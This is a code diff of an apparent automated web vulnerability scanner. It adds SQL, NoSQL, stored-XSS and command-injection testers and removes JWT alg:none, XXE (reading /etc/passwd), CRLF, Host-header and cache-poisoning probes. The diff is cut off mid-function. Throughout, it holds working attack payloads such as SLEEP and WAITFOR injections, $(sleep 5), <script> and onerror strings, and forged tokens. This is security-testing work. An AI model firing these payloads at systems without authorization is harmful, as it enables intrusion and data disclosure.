-            header = base64.urlsafe_b64decode(header_b64).decode("utf-8", errors="replace")
-            results.append(f"Header: {header}")
-            
-            # Check alg:none
-            if '"alg":"none"' in header.lower().replace(" ", "") or '"alg":"None"' in header:
-                results.append("[!!!] CRITICAL: Algorithm 'none' vulnerability!")
-            if '"hs256"' in header.lower():
-                results.append("[!] HS256 used - check for algorithm confusion attack (HS256→RS256)")
-            
-            # Decode payload
-            payload_b64 = parts[1] + "=" * (4 - len(parts[1]) % 4)
-            payload = base64.urlsafe_b64decode(payload_b64).decode("utf-8", errors="replace")
-            results.append(f"Payload: {payload}")
-            
-            # Check expiration
-            import json as _json
-            try:
-                payload_data = _json.loads(payload)
-                exp = payload_data.get("exp")
-                if exp:
-                    import time as _time
-                    if exp < _time.time():
-                        results.append("[!] Token EXPIRED!")
-                    else:
-                        results.append(f"[*] Expires: {datetime.fromtimestamp(exp).isoformat()}")
-                else:
-                    results.append("[!] No expiration (exp) claim - token never expires!")
-                
-                if "admin" in str(payload_data).lower() or "role" in str(payload_data).lower():
-                    results.append("[!] Privilege-related claims found - test for privilege escalation")
-            except Exception:
-                pass
-                
-        except Exception as e:
-            results.append(f"[*] Decode error: {e}")
-        
-        # Test none algorithm attack
-        none_token = base64.urlsafe_b64encode(b'{"alg":"none","typ":"JWT"}').decode().rstrip("=")
-        none_jwt = f"{none_token}.{parts[1]}."
-        if url:
-            out, err, code = self._ssh(
-                f"curl -s -o /dev/null -w '%{{http_code}}' -H 'Authorization: Bearer {none_jwt}' {self._sanitize_shell_arg(url)}",
-                timeout=15)
-            resp = out or err or ""
-            if "200" in resp or "30" in resp:
-                results.append(f"[!!!] CRITICAL: 'none' algorithm accepted! Status: {resp}")
-            else:
-                results.append(f"[*] 'none' alg rejected (status: {resp})")
-        
-        return True, "\n".join(results)
 
     # -- C2: Brute Force (wire Hydra) --
     def _tool_hydra_brute(self, args: dict) -> tuple[bool, str]:
@@ -2684,37 +2103,6 @@ class ToolExecutor:
         return True, "\n".join(results)
 
     # -- H5: XXE Testing --
-    def _tool_xxe_test(self, args: dict) -> tuple[bool, str]:
-        """Test for XML External Entity injection."""
-        url = self._validate_url(args.get("url", ""))
-        if not url:
-            return False, "ERROR: Invalid URL"
-        cookie = self._get_cookie_flag()
-        
-        xxe_payloads = [
-            # Basic XXE
-            '<?xml version="1.0"?><!DOCTYPE foo [<!ENTITY xxe SYSTEM "file:///etc/passwd">]><foo>&xxe;</foo>',
-            # XXE via parameter entity
-            '<?xml version="1.0"?><!DOCTYPE foo [<!ENTITY % pe SYSTEM "file:///etc/passwd">%pe;]><foo>test</foo>',
-        ]
-        
-        results = []
-        for payload in xxe_payloads:
-            safe_payload = self._sanitize_shell_arg(payload)
-            out, err, code = self._ssh(
-                f"curl -s -X POST {self._sanitize_shell_arg(url)} -H 'Content-Type: application/xml' "
-                f"-d {safe_payload}{cookie} 2>/dev/null",
-                timeout=20)
-            resp = out or err or ""
-            if any(ind in resp for ind in ["root:", "/bin/bash", "daemon:"]):
-                results.append(f"[!!!] XXE CONFIRMED - File disclosure!")
-                results.append(f"Payload: {payload[:100]}")
-                results.append(resp[:1000])
-                return True, "\n".join(results)
-            elif "error" not in resp.lower() and len(resp) > 10:
-                results.append(f"[*] XML accepted, response: {resp[:200]}")
-        
-        return True, "\n".join(results) if results else "[*] XXE not detected or XML not accepted."
 
     # -- H4: File Upload Testing --
     def _tool_execute_exploit_chain(self, args: dict) -> tuple[bool, str]:
@@ -2998,63 +2386,8 @@ class ToolExecutor:
         return True, "\n".join(results)
 
     # -- H13: CRLF Injection Testing --
-    def _tool_crlf_test(self, args: dict) -> tuple[bool, str]:
-        """Test for CRLF injection."""
-        url = self._validate_url(args.get("url", ""))
-        if not url:
-            return False, "ERROR: Invalid URL"
-        param = args.get("param", "")
-        payloads = [
-            "%0d%0aInjected-Header:CRLF-Test",
-            "%0d%0a%0d%0a<script>alert(1)</script>",
-            "\\r\\nX-Injected: true",
-        ]
-        
-        results = []
-        import urllib.parse
-        for payload in payloads:
-            if param:
-                test_url = f"{url}?{param}={payload}" if "?" not in url else f"{url}&{param}={payload}"
-            else:
-                test_url = f"{url}/{payload}"
-            
-            out, err, code = self._ssh(
-                f"curl -s -I {self._sanitize_shell_arg(test_url)} 2>/dev/null", timeout=15)
-            resp = out or err or ""
-            if "injected-header" in resp.lower() or "x-injected" in resp.lower() or "crlf-test" in resp.lower():
-                results.append(f"[!!!] CRLF INJECTION CONFIRMED!")
-                results.append(f"  Payload: {payload}")
-                results.append(resp)
-                return True, "\n".join(results)
-        
-        return True, "[*] CRLF injection not detected."
 
     # -- H14: Host Header Injection Testing --
-    def _tool_host_header_test(self, args: dict) -> tuple[bool, str]:
-        """Test for host header injection."""
-        url = self._validate_url(args.get("url", ""))
-        if not url:
-            return False, "ERROR: Invalid URL"
-        evil_hosts = ["evil.com", "127.0.0.1", "localhost", "169.254.169.254"]
-        
-        results = []
-        for evil_host in evil_hosts:
-            out, err, code = self._ssh(
-                f"curl -s -H 'Host: {evil_host}' -H 'X-Forwarded-Host: {evil_host}' {self._sanitize_shell_arg(url)} 2>/dev/null | head -100",
-                timeout=15)
-            resp = out or err or ""
-            if evil_host in resp and evil_host != "127.0.0.1":
-                results.append(f"[!] HOST HEADER REFLECTED: {evil_host}")
-                results.append(resp[:500])
-        
-        # Password reset poisoning test
-        out, err, code = self._ssh(
-            f"curl -s -I -H 'Host: evil.com' {self._sanitize_shell_arg(url)} 2>/dev/null", timeout=15)
-        resp = out or err or ""
-        if "evil.com" in resp:
-            results.append("[!!!] Host header value reflected in response headers - potential password reset poisoning!")
-        
-        return True, "\n".join(results) if results else "[*] No host header injection detected."
 
     # -- H6: HTTP Request Smuggling --
     @staticmethod
@@ -3426,32 +2759,6 @@ class ToolExecutor:
         return True, "\n".join(results) if results else "[*] No deserialization indicators found."
 
     # -- M1: Cache Poisoning Testing --
-    def _tool_cache_poison_test(self, args: dict) -> tuple[bool, str]:
-        """Test for web cache poisoning."""
-        url = self._validate_url(args.get("url", ""))
-        if not url:
-            return False, "ERROR: Invalid URL"
-        
-        # Test unkeyed headers
-        headers_to_test = [
-            ("X-Forwarded-Host", "evil.com"),
-            ("X-Original-URL", "/admin"),
-            ("X-Rewrite-URL", "/admin"),
-            ("X-Forwarded-Scheme", "nothttps"),
-        ]
-        
-        results = []
-        for header, value in headers_to_test:
-            out, err, code = self._ssh(
-                f"curl -s -H '{header}: {value}' {self._sanitize_shell_arg(url)} 2>/dev/null | head -100",
-                timeout=15)
-            resp = out or err or ""
-            if value in resp:
-                results.append(f"[!] CACHE POISONING VECTOR: {header} value reflected!")
-                results.append(f"  Header: {header}: {value}")
-                results.append(f"  Reflected in: {resp[:200]}")
-        
-        return True, "\n".join(results) if results else "[*] No cache poisoning vectors detected."
 
     # -- M6: Rate Limiting Testing --
     def _tool_rate_limit_test(self, args: dict) -> tuple[bool, str]:
@@ -4023,3 +3330,2423 @@ class ToolExecutor:
         vuln = result.parsed_data.get("vulnerable", False) if result.parsed_data else False
         prefix = "[!!!] SESSION FIXATION CONFIRMED" if vuln else "[*] Session fixation not confirmed"
         return True, f"{prefix}\n{result.stdout[:2000]}"
+
+    _REAL_USER_AGENTS = (
+        "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/126.0.0.0 Safari/537.36",
+        "Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) AppleWebKit/605.1.15 (KHTML, like Gecko) Version/17.4.1 Safari/605.1.15",
+        "Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/125.0.0.0 Safari/537.36",
+        "Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:127.0) Gecko/20100101 Firefox/127.0",
+        "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/126.0.0.0 Safari/537.36 Edg/126.0.0.0",
+    )
+
+    _NOSQL_ERROR_SIGNATURES = [
+        "mongoerror", "mongo", "bson", "mongoose", "couchdb", "unexpected token",
+        "casterror", "e11000", "$where", "failed to parse", "not a valid objectid",
+        "cannot use '$", "unknown operator",
+    ]
+
+    _CRAWL_SKIP_EXT = (
+        ".css", ".png", ".jpg", ".jpeg", ".gif", ".svg", ".ico", ".woff", ".woff2",
+        ".ttf", ".eot", ".pdf", ".zip", ".gz", ".tar", ".mp4", ".mp3", ".webp", ".map",
+    )
+
+    _SQL_ERROR_SIGNATURES = {
+        "MySQL": ["you have an error in your sql syntax", "warning: mysql", "mysqli_sql_exception",
+                  "mysqli_", "mysql_fetch", "mysql_num_rows", "supplied argument is not a valid mysql",
+                  "check the manual that corresponds to your mysql",
+                  "check the manual that corresponds to your mariadb"],
+        "PostgreSQL": ["pg_query(", "pg::syntaxerror", "pg::", "psql:", "syntax error at or near",
+                       "unterminated quoted string at or near", "pg_catalog"],
+        "MSSQL": ["unclosed quotation mark", "microsoft ole db provider", "odbc sql server driver",
+                  "microsoft sql native client", "incorrect syntax near",
+                  "system.data.sqlclient.sqlexception"],
+        "Oracle": ["ora-01756", "ora-00933", "ora-00921", "ora-00936", "ora-00917", "oracle error",
+                   "quoted string not properly terminated"],
+        "SQLite": ["sqlite3::", "sqlite_error", "sqlite3.operationalerror", "sqlitemanager",
+                   "unrecognized token:"],
+    }
+
+    _CSRF_TOKEN_MARKERS = (
+        'csrf', '_token', 'authenticity_token', 'csrfmiddlewaretoken',
+        '__requestverificationtoken', 'antiforgery', 'xsrf', 'csrf_token',
+    )
+
+    _SENSITIVE_PATH_MARKERS = (
+        "admin", "administrator", "/config", "dashboard", "/manage", "phpmyadmin",
+        "wp-admin", "superuser", "/console", "internal", "/backup", "/sysadmin",
+    )
+
+    _WEB_AUDIT_CAT_MAP = {
+        "cmdi": "rce", "command_injection": "rce", "os_command_injection": "rce",
+        "sqli": "sqli", "nosqli": "nosqli", "xss": "xss", "stored_xss": "xss",
+        "lfi": "lfi", "rfi": "lfi", "ssti": "ssti", "ssrf": "ssrf", "xxe": "xxe",
+        "open_redirect": "open_redirect", "redirect": "open_redirect",
+        "crlf": "crlf", "headers": "headers", "security_headers": "headers",
+        "cors": "cors", "csrf": "csrf", "idor": "idor", "jwt": "jwt",
+    }
+
+    def _tool_sqli_test(self, args: dict) -> tuple[bool, str]:
+        """Native SQL-injection detector: error-based, boolean-based AND time-based
+        blind — no sqlmap required, and a fast first pass before the heavy tool.
+
+        Error-based: a syntax-breaking quote surfaces a DB error absent from the
+        baseline (and the engine is fingerprinted). Boolean-based: TRUE condition
+        matches the baseline page while FALSE diverges. Time-based: an engine-specific
+        SLEEP delays the response ~5s, re-confirmed to defeat network jitter.
+        Auth-aware (rides the session). Args: url, param, method(GET/POST), data.
+        """
+        import urllib.parse as _up
+        import time as _t
+        url = self._validate_url(args.get("url", ""))
+        if not url:
+            return False, "ERROR: Invalid URL"
+        is_post = str(args.get("method", "GET")).upper() == "POST" or bool(args.get("data"))
+        extra_data = str(args.get("data", ""))
+        base, param, bval = self._pick_param(url, args)
+        if not param:
+            return False, ("ERROR: sqli_test needs a parameter (?param=value in url, or param=...). "
+                           "Use crawl_and_extract_params to find params first.")
+        if self._is_anti_csrf_param(param):
+            return True, (f"[*] Skipping SQLi test on '{param}': it is an anti-CSRF/session token, not a "
+                          f"data parameter. Errors near it come from the page itself, not injection "
+                          f"(this avoids the classic user_token false positive).")
+
+        def fetch(payload: str) -> str:
+            if is_post:
+                body = f"{param}={_up.quote(payload)}" + (f"&{extra_data}" if extra_data else "")
+                out, _, _ = self._curl(url, method="POST", data=body,
+                                       include_response_headers=False, follow=False, timeout=15)
+            else:
+                out, _, _ = self._curl(self._inject_get(base, param, payload),
+                                       include_response_headers=False, follow=False, timeout=15)
+            return out or ""
+
+        def timed(payload: str) -> float:
+            if is_post:
+                body = f"{param}={_up.quote(payload)}" + (f"&{extra_data}" if extra_data else "")
+                el, _ = self._timed_request(url, method="POST", data=body)
+            else:
+                el, _ = self._timed_request(self._inject_get(base, param, payload))
+            return el
+
+        baseline = fetch(bval)
+        base_engine = self._identify_sql_error(baseline)  # baseline should have NO SQL error
+
+        # ── 1) Error-based ──
+        for q in ["'", '"', "')", "';", "`", "\\", "'||'"]:
+            body = fetch(bval + q)
+            engine = self._identify_sql_error(body)
+            if engine and not base_engine:
+                return True, self._truncate(
+                    f"[!!!] SQL INJECTION (error-based) CONFIRMED — {engine} error triggered by "
+                    f"'{q}' in param '{param}'.\nURL: {base} [param={param}]\n\nEvidence:\n"
+                    + "\n".join(l for l in body.splitlines() if self._identify_sql_error(l))[:400])
+
+        # ── 2) Boolean-based (confirmed with a 2nd constant pair; WAF/error pages rejected) ──
+        # TRUE should look like baseline; FALSE should diverge. A single divergence can be a
+        # rate-limit/error page served to the FALSE probe, so we REQUIRE the pattern to reproduce
+        # with a different constant pair AND reject responses that look like a WAF/block page.
+        def _bool_hit(tp: str, fp: str):
+            r_t = fetch(tp)
+            r_f = fetch(fp)
+            if not r_t or not r_f:
+                return None
+            if self._looks_like_block(r_t) or self._looks_like_block(r_f):
+                return None
+            stb = self._len_ratio(r_t, baseline)   # TRUE vs baseline → high
+            stf = self._len_ratio(r_t, r_f)        # TRUE vs FALSE → low
+            if stb >= 0.95 and stf <= 0.85 and abs(len(r_t) - len(r_f)) > 40:
+                return (stb, stf, abs(len(r_t) - len(r_f)))
+            return None
+
+        bool_sets = [
+            ((f"{bval}' AND '1'='1", f"{bval}' AND '1'='2"), (f"{bval}' AND '7'='7", f"{bval}' AND '7'='8")),
+            ((f'{bval}" AND "1"="1', f'{bval}" AND "1"="2'), (f'{bval}" AND "7"="7', f'{bval}" AND "7"="8')),
+            ((f"{bval} AND 1=1", f"{bval} AND 1=2"), (f"{bval} AND 7=7", f"{bval} AND 7=8")),
+            ((f"{bval}') AND ('1'='1", f"{bval}') AND ('1'='2"), (f"{bval}') AND ('7'='7", f"{bval}') AND ('7'='8")),
+        ]
+        for (t_pl, f_pl), (t2, f2) in bool_sets:
+            h1 = _bool_hit(t_pl, f_pl)
+            if not h1:
+                continue
+            h2 = _bool_hit(t2, f2)   # must reproduce with DIFFERENT constants
+            if not h2:
+                continue
+            return True, self._truncate(
+                f"[!!!] SQL INJECTION (boolean-based blind) CONFIRMED in param '{param}'.\n"
+                f"TRUE≈baseline (sim {h1[0]:.2f}), FALSE diverges (sim {h1[1]:.2f}, Δlen {h1[2]}); "
+                f"reproduced with a 2nd constant pair (Δlen {h2[2]}).\n"
+                f"Payloads: {t_pl!r} vs {f_pl!r}\nURL: {base} [param={param}]")
+
+        # ── 3) Time-based blind (re-confirmed) ──
+        base_t = timed(bval)
+        sleepers = [
+            f"{bval}' AND SLEEP(5)-- -", f"{bval}' AND SLEEP(5)#", f"{bval} AND SLEEP(5)",
+            f"{bval}') AND SLEEP(5)-- -", f"{bval}';WAITFOR DELAY '0:0:5'--",
+            f"{bval}' || pg_sleep(5)-- -", f"{bval}') OR pg_sleep(5)--",
+        ]
+        for pl in sleepers:
+            t1 = timed(pl)
+            if t1 - max(base_t, 0) >= 4.0 and t1 >= 4.5:
+                t2 = timed(pl)  # re-confirm to defeat jitter
+                if t2 >= 4.5:
+                    return True, self._truncate(
+                        f"[!!!] SQL INJECTION (time-based blind) CONFIRMED in param '{param}'.\n"
+                        f"SLEEP(5) delayed the response to {t1:.1f}s / {t2:.1f}s (baseline {base_t:.1f}s).\n"
+                        f"Payload: {pl!r}\nURL: {base} [param={param}]")
+
+        return True, (f"[*] No SQLi confirmed (error/boolean/time) for param '{param}' at {base}. "
+                      f"Consider sqlmap_url for deeper testing.")
+
+    def _tool_nosqli_test(self, args: dict) -> tuple[bool, str]:
+        """NoSQL injection detector (MongoDB & friends) — an entire class the SQL
+        tools miss. Tests operator injection via query-string bracket syntax
+        (``param[$ne]=x``, ``param[$gt]=``, ``param[$regex]=``) and a JSON body
+        ``{"param":{"$ne":null}}``, and looks for (a) an auth/logic bypass — the
+        operator response diverging from a benign baseline, especially a 200 where
+        the baseline was 401/403 — or (b) a NoSQL driver error. Auth-aware.
+        Args: url, param, method, data.
+        """
+        import urllib.parse as _up
+        url = self._validate_url(args.get("url", ""))
+        if not url:
+            return False, "ERROR: Invalid URL"
+        base, param, bval = self._pick_param(url, args)
+        if not param:
+            return False, "ERROR: nosqli_test needs a parameter (?param=value or param=...)."
+
+        # Baseline (benign value) — capture status + body.
+        b_out, b_err, _ = self._curl(self._inject_get(base, param, bval),
+                                     include_response_headers=True, follow=False, timeout=15)
+        b_resp = b_out or b_err or ""
+        bm = re.search(r'http/\d(?:\.\d)?\s+(\d{3})', b_resp, re.I)
+        b_status = bm.group(1) if bm else "0"
+        b_body = b_resp.split("\r\n\r\n", 1)[-1]
+
+        def _op_url(k: str, v: str) -> str:
+            # Replace the plain `param=...` with the operator form `param[$ne]=...` (remove the
+            # original so the app actually evaluates the operator, not both).
+            sp = _up.urlsplit(base)
+            pairs = [(pk, pv) for pk, pv in _up.parse_qsl(sp.query, keep_blank_values=True) if pk != param]
+            pairs.append((k, v))
+            return _up.urlunsplit((sp.scheme, sp.netloc, sp.path,
+                                   _up.urlencode(pairs, quote_via=_up.quote), sp.fragment))
+
+        # Operator payloads via bracket syntax on the query string.
+        operator_variants = [
+            (f"{param}[$ne]", bval),
+            (f"{param}[$ne]", ""),
+            (f"{param}[$gt]", ""),
+            (f"{param}[$regex]", ".*"),
+        ]
+        larger_hits = []   # (operator, size) — a bare size-diff is weak (the operator form drops the
+                           # real param, so a non-Mongo app may just return a default listing); require
+                           # >=2 operators to reproduce before reporting, and never as high severity.
+        for k, v in operator_variants:
+            out, err, _ = self._curl(_op_url(k, v), include_response_headers=True, follow=False, timeout=15)
+            resp = out or err or ""
+            m = re.search(r'http/\d(?:\.\d)?\s+(\d{3})', resp, re.I)
+            status = m.group(1) if m else "0"
+            body = resp.split("\r\n\r\n", 1)[-1]
+            if any(s in body.lower() for s in self._NOSQL_ERROR_SIGNATURES):
+                return True, self._truncate(
+                    f"[!!!] NoSQL INJECTION (error-based) — driver error from operator '{k}'.\n"
+                    f"Param: {param}  URL: {base}\n\n{body[:400]}")
+            # Auth/logic bypass: benign was blocked but the operator gets through (strong signal).
+            if b_status in ("401", "403") and status == "200" and len(body) > 64 \
+                    and not self._looks_like_block(body):
+                return True, self._truncate(
+                    f"[!!!] NoSQL INJECTION (auth/logic bypass) — operator '{k}' returned HTTP 200 "
+                    f"where the benign value returned {b_status}.\nParam: {param}  URL: {base}")
+            # Larger/different dataset — collect; confirm only if MULTIPLE operators reproduce it.
+            if status == "200" and b_status == "200" and not self._looks_like_block(body) \
+                    and self._len_ratio(body, b_body) < 0.6 and len(body) > len(b_body) + 200:
+                larger_hits.append((k, len(body)))
+        if len(larger_hits) >= 2:
+            ops = ", ".join(k for k, _ in larger_hits)
+            return True, self._truncate(
+                f"[low] NoSQL injection LIKELY (tentative) — {len(larger_hits)} operators ({ops}) each "
+                f"returned a substantially larger result than the baseline ({b_status}/{len(b_body)}B), "
+                f"suggesting the query filter was bypassed. Confirm manually (operator vs a non-existent "
+                f"value).\nParam: {param}  URL: {base}")
+
+        # JSON body operator injection (for JSON APIs).
+        for jbody in (f'{{"{param}":{{"$ne":null}}}}', f'{{"{param}":{{"$gt":""}}}}'):
+            out, err, _ = self._curl(url, method="POST", data=jbody,
+                                     headers={"Content-Type": "application/json"},
+                                     include_response_headers=True, follow=False, timeout=15)
+            resp = out or err or ""
+            body = resp.split("\r\n\r\n", 1)[-1]
+            if any(s in body.lower() for s in self._NOSQL_ERROR_SIGNATURES):
+                return True, self._truncate(
+                    f"[!!!] NoSQL INJECTION (JSON operator, error-based) — {param} $ne/$gt triggered a "
+                    f"driver error.\nURL: {url}\n\n{body[:400]}")
+
+        return True, f"[*] No NoSQL injection signal for param '{param}' at {base}."
+
+    def _tool_stored_xss_test(self, args: dict) -> tuple[bool, str]:
+        """Two-step STORED (persistent) XSS test — the class ``xss_test`` (reflected
+        only) cannot see.
+
+        Step 1: inject uniquely-tagged, tag-bearing payloads into ``param`` at the
+        injection endpoint (POST by default — comments/profiles/messages), carrying
+        the authenticated session via ``_curl``.
+        Step 2: fetch OTHER pages (an explicit ``check_url``, else the endpoint's own
+        GET view, the site root, and pages already discovered in the KB) and confirm
+        a payload comes back VERBATIM (tag intact, not entity-encoded) on a request
+        that did not itself carry the payload → the value was stored and is served
+        unescaped to other users.
+
+        Args: url, param, method(POST), data(extra body, "a=1&b=2"), check_url(optional).
+        """
+        import urllib.parse as _up
+        url = self._validate_url(args.get("url", ""))
+        if not url:
+            return False, "ERROR: Invalid URL"
+        param = re.sub(r'[^A-Za-z0-9_\-\[\]]', '', str(args.get("param", "")))[:60]
+        if not param:
+            return False, "ERROR: stored_xss_test needs a 'param' (the field that gets stored)."
+        method = str(args.get("method", "POST")).upper()
+        extra = str(args.get("data", ""))
+
+        import uuid as _uuid
+        canary = f"sx{_uuid.uuid4().hex[:10]}"
+        # Tag-bearing payloads: their verbatim presence in a page body proves the
+        # markup survived unescaped (an encoded store would render &lt;script&gt;…).
+        payloads = [
+            f"<script>/*{canary}*/</script>",
+            f'"><svg onload="/*{canary}*/">',
+            f'<img src=x onerror="/*{canary}*/">',
+            f"'><b>{canary}</b>",
+        ]
+
+        # ── Step 1: inject each payload (authenticated via _curl) ──
+        for p in payloads:
+            if method == "GET":
+                inj = self._set_url_param(url, param, _up.quote(p, safe=""), encode=False)
+                self._curl(inj, include_response_headers=False, follow=True, timeout=15)
+            else:
+                body = f"{param}={_up.quote(p)}"
+                if extra:
+                    body += f"&{extra}"
+                self._curl(url, method=method, data=body, include_response_headers=False,
+                           follow=True, timeout=15)
+
+        # ── Step 2: build the list of pages to check for persistence ──
+        candidates = []
+        check_url = self._validate_url(args.get("check_url", "")) if args.get("check_url") else ""
+        if check_url:
+            candidates.append(check_url)
+        candidates.append(url.split("?")[0])          # the endpoint's own GET view
+        tgt = self._get_target()
+        if tgt:
+            candidates.append(tgt if tgt.startswith("http") else "http://" + tgt)
+        try:
+            if self._engine_ref and hasattr(self._engine_ref, "kb"):
+                for u in self._engine_ref.kb.urls_discovered:
+                    base = u.split("?")[0]
+                    if base not in candidates:
+                        candidates.append(base)
+                    if len(candidates) >= 8:
+                        break
+        except Exception:
+            pass
+        # de-dup, keep order
+        seen, uniq = set(), []
+        for c in candidates:
+            if c and c not in seen:
+                seen.add(c)
+                uniq.append(c)
+
+        # ── Verify: a payload must appear VERBATIM on a fetched (payload-free) page ──
+        for cand in uniq:
+            out, err, _ = self._curl(cand, include_response_headers=True, follow=True, timeout=15)
+            resp = out or err or ""
+            parts = resp.split("\r\n\r\n", 1)
+            headers = parts[0].lower() if parts else ""
+            page = parts[1] if len(parts) > 1 else resp
+            is_html = ("text/html" in headers or "application/xhtml" in headers
+                       or "content-type" not in headers)
+            if not is_html:
+                continue
+            for p in payloads:
+                if p in page:
+                    return True, self._truncate(
+                        f"[!!!] STORED XSS CONFIRMED (persistent)!\n"
+                        f"Injected at: {method} {url} (param '{param}')\n"
+                        f"Renders UNESCAPED at: {cand}\n"
+                        f"Payload: {p}\n"
+                        f"Canary: {canary}\n"
+                        f"Impact: executes in every visitor's browser (session theft, account takeover).")
+            # Weaker signal: canary persisted but was encoded (HTML injection blocked)
+            if canary in page:
+                return True, self._truncate(
+                    f"[!] Stored INPUT persisted but appears ESCAPED at {cand} "
+                    f"(canary '{canary}' present, markup neutralised). Not exploitable as XSS; "
+                    f"try context-specific payloads (attribute/JS/URL context).")
+        return True, (f"[*] Stored XSS not confirmed for param '{param}' at {url}. "
+                      f"Canary '{canary}' did not surface on {len(uniq)} checked page(s). "
+                      f"If the value renders on a page behind another action, pass check_url=THAT_PAGE.")
+
+    def _tool_cmdi_test(self, args: dict) -> tuple[bool, str]:
+        """Native OS command-injection detector — time-based (engine-agnostic
+        ``sleep``) and marker/echo based — no commix required. Auth-aware.
+        Args: url, param, method, data.
+        """
+        import urllib.parse as _up
+        import uuid as _uuid
+        url = self._validate_url(args.get("url", ""))
+        if not url:
+            return False, "ERROR: Invalid URL"
+        is_post = str(args.get("method", "GET")).upper() == "POST" or bool(args.get("data"))
+        extra_data = str(args.get("data", ""))
+        base, param, bval = self._pick_param(url, args)
+        if not param:
+            return False, "ERROR: cmdi_test needs a parameter (?param=value or param=...)."
+
+        def _get_url(payload: str) -> str:
+            # Payloads carrying a PRE-ENCODED separator (e.g. "%0a" newline) must reach the server
+            # verbatim — routing them through _inject_get would re-quote '%'→'%25' and the newline
+            # separator would never materialise. Keep '%' safe for those; encode plain payloads once.
+            if "%" in payload:
+                return self._set_url_param(base, param, payload, encode=False)
+            return self._inject_get(base, param, payload)
+
+        def _post_body(payload: str) -> str:
+            # Keep '%' unescaped so a pre-encoded "%0a" survives into the body; everything else quoted.
+            return f"{param}={_up.quote(payload, safe='%')}" + (f"&{extra_data}" if extra_data else "")
+
+        def timed(payload: str) -> float:
+            if is_post:
+                el, _ = self._timed_request(url, method="POST", data=_post_body(payload))
+            else:
+                el, _ = self._timed_request(_get_url(payload))
+            return el
+
+        def fetch(payload: str) -> str:
+            if is_post:
+                out, _, _ = self._curl(url, method="POST", data=_post_body(payload),
+                                       include_response_headers=False, follow=False, timeout=15)
+            else:
+                out, _, _ = self._curl(_get_url(payload),
+                                       include_response_headers=False, follow=False, timeout=15)
+            return out or ""
+
+        # ── Marker/echo based (in-band): unique token echoed back proves execution ──
+        canary = _uuid.uuid4().hex[:12]
+        marker_payloads = [
+            f"{bval};echo {canary}", f"{bval}|echo {canary}", f"{bval}&&echo {canary}",
+            f"{bval}`echo {canary}`", f"{bval}$(echo {canary})", f"{bval}%0aecho {canary}",
+        ]
+        for pl in marker_payloads:
+            body = fetch(pl)
+            # The literal canary must appear WITHOUT the surrounding "echo " command text
+            # (else it's just reflection of our input, not execution).
+            if canary in body and f"echo {canary}" not in body:
+                return True, self._truncate(
+                    f"[!!!] COMMAND INJECTION CONFIRMED (in-band) in param '{param}'.\n"
+                    f"Injected `echo {canary}`; output '{canary}' returned WITHOUT the command text "
+                    f"(proves execution).\nPayload: {pl!r}\nURL: {base} [param={param}]")
+
+        # ── Time-based blind: sleep delays the response, re-confirmed against a FRESH control ──
+        base_t = timed(bval)
+        sleepers = [
+            f"{bval};sleep 5", f"{bval}|sleep 5", f"{bval}&&sleep 5", f"{bval}`sleep 5`",
+            f"{bval}$(sleep 5)", f"{bval}%0asleep 5", f"{bval}& ping -n 6 127.0.0.1",
+        ]
+        for pl in sleepers:
+            t1 = timed(pl)
+            if t1 - max(base_t, 0) >= 4.0 and t1 >= 4.5:
+                # Re-confirm with a FRESH control AND the slow payload; the DELTA (slow - control)
+                # must persist, so a one-off latency spike on a loaded/jittery target cannot pass.
+                c2 = timed(bval)
+                t2 = timed(pl)
+                if t2 >= 4.5 and (t2 - max(c2, 0)) >= 4.0:
+                    return True, self._truncate(
+                        f"[!!!] COMMAND INJECTION CONFIRMED (time-based blind) in param '{param}'.\n"
+                        f"`sleep 5` delayed the response to {t1:.1f}s then {t2:.1f}s over fresh controls "
+                        f"({base_t:.1f}s / {c2:.1f}s).\nPayload: {pl!r}\nURL: {base} [param={param}]")
+
+        return True, f"[*] No command injection confirmed for param '{param}' at {base}."
+
+    def _tool_access_control_test(self, args: dict) -> tuple[bool, str]:
+        """Broken Access Control / privilege-escalation test across identities.
+
+        Compares how the SAME privileged endpoints respond to different privilege
+        levels — the authorization dimension that per-request tools (idor_test,
+        api_bola) only sample. Two modes, combinable:
+          • anonymous vs current session  → detects MISSING authentication (a
+            privileged page reachable with no/low session).
+          • low_cookies vs high_cookies   → detects VERTICAL privilege escalation
+            (a low-priv session receiving the high-priv session's content).
+
+        Args: urls / url (space/comma list; else sensitive URLs from the KB),
+              low_cookies, high_cookies ("k=v; k2=v2"). With none given, low defaults
+              to the current authenticated session and it is compared to anonymous.
+        """
+        urls = []
+        raw = args.get("urls") or args.get("url") or ""
+        if raw:
+            for u in re.split(r'[\s,]+', str(raw)):
+                v = self._validate_url(u)
+                if v:
+                    urls.append(v)
+        if not urls:
+            urls = self._sensitive_urls_from_kb()
+        if not urls:
+            return True, ("[*] access_control_test: no URLs to test. Pass urls=... or run "
+                          "crawl_and_extract_params/gobuster_dir first so privileged paths are in the KB.")
+
+        low_cookie = str(args.get("low_cookies", "")).strip()
+        if not low_cookie and self._auth_cookies:
+            low_cookie = "; ".join(f"{k}={v}" for k, v in self._auth_cookies.items())
+        high_cookie = str(args.get("high_cookies", "")).strip()
+
+        findings, rows = [], []
+        for url in urls[:12]:
+            sensitive = self._is_sensitive_path(url)
+            anon = self._fetch_identity(url, "")
+            low = self._fetch_identity(url, low_cookie) if low_cookie else None
+            high = self._fetch_identity(url, high_cookie) if high_cookie else None
+
+            def _reachable(r):
+                return r and r[0] == "200" and not r[2] and r[1] > 256
+
+            row = f"  {url}\n     anon={anon[0]}/{anon[1]}B{' (login/deny)' if anon[2] else ''}"
+            if low:
+                row += f"   low={low[0]}/{low[1]}B{' (login/deny)' if low[2] else ''}"
+            if high:
+                row += f"   high={high[0]}/{high[1]}B{' (login/deny)' if high[2] else ''}"
+            rows.append(row)
+
+            def _similar(r1, r2):
+                return abs(r1[1] - r2[1]) <= max(64, int(0.1 * max(r1[1], r2[1], 1)))
+
+            # (1) Anonymous reaches a privileged resource. A public page returns 200 to EVERYONE,
+            # so this is only a finding when we can show the resource is otherwise gated: if we have
+            # an authenticated session and anon gets the SAME substantive content as it, the auth gate
+            # does nothing → high. Without a session to compare, report INFO (needs a session), never
+            # a bare high off the path name alone.
+            if sensitive and _reachable(anon):
+                if low and _reachable(low) and _similar(anon, low):
+                    findings.append(
